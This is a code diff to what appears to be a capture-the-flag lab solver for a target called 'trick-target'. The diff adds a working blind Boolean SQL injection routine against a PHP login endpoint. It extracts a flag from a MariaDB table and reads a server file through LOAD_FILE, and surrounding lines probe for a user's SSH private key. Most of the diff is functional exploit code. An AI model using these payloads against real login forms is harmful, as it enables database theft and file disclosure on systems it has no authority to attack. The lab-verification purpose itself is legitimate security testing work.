@@ -11,6 +11,8 @@ from urllib.request import Request, urlopen
 
 TARGET = os.environ.get("TARGET", "trick-target")
 BASE = "http://" + TARGET
+DATABASE_FLAG = os.environ["EXPECTED_DATABASE_FLAG"]
+FILE_FLAG = os.environ["EXPECTED_FILE_FLAG"]
 USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
 KEY_PATH = "/tmp/trick-michael-id_rsa"
@@ -41,6 +43,27 @@ def login_probe(username):
         "/ajax.php?action=login",
         {"username": username, "password": "not-the-password"},
     ).strip()
+
+def extract_blind(expression, expected):
+    """Recover a 22-character TTP Flag through the real login Boolean oracle."""
+    recovered = []
+    for position in range(1, len(expected) + 1):
+        low, high = 32, 126
+        while low < high:
+            middle = (low + high) // 2
+            predicate = (
+                "ASCII(SUBSTRING((" + expression + ")," +
+                str(position) + ",1))>" + str(middle)
+            )
+            payload = "' OR IF(" + predicate + ",1,0)=1 -- -"
+            if login_probe(payload) == "1":
+                low = middle + 1
+            else:
+                high = middle
+        recovered.append(chr(low))
+    value = "".join(recovered)
+    assert value == expected, f"blind SQL extraction mismatch: {value!r}"
+    return value
 
 def ssh(command, *, timeout=15, check=True):
     return run(
@@ -86,7 +109,19 @@ def main():
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
     assert login_probe(denied_key) == "1", "MariaDB should not be able to read Michael's mode-0600 private key"
-    print("PASS: login SQLi, boolean file-content inference and OS permission boundary")
+    database_flag = extract_blind(
+        "SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'",
+        DATABASE_FLAG,
+    )
+    assert database_flag == DATABASE_FLAG
+    file_flag = extract_blind(
+        "TRIM(LOAD_FILE('/opt/trick/flags/file-disclosure.txt'))",
+        FILE_FLAG,
+    )
+    assert file_flag == FILE_FLAG
+    print("PASS: SQLi Boolean oracle extracted the real MariaDB Challenge Flag")
+    print("PASS: LOAD_FILE extracted a separate Flag from a mysql-readable file")
+    print("PASS: login SQLi, file-content inference and OS permission boundary")
 
     print("== Genuine PHP include traversal ==")
     passwd = http(
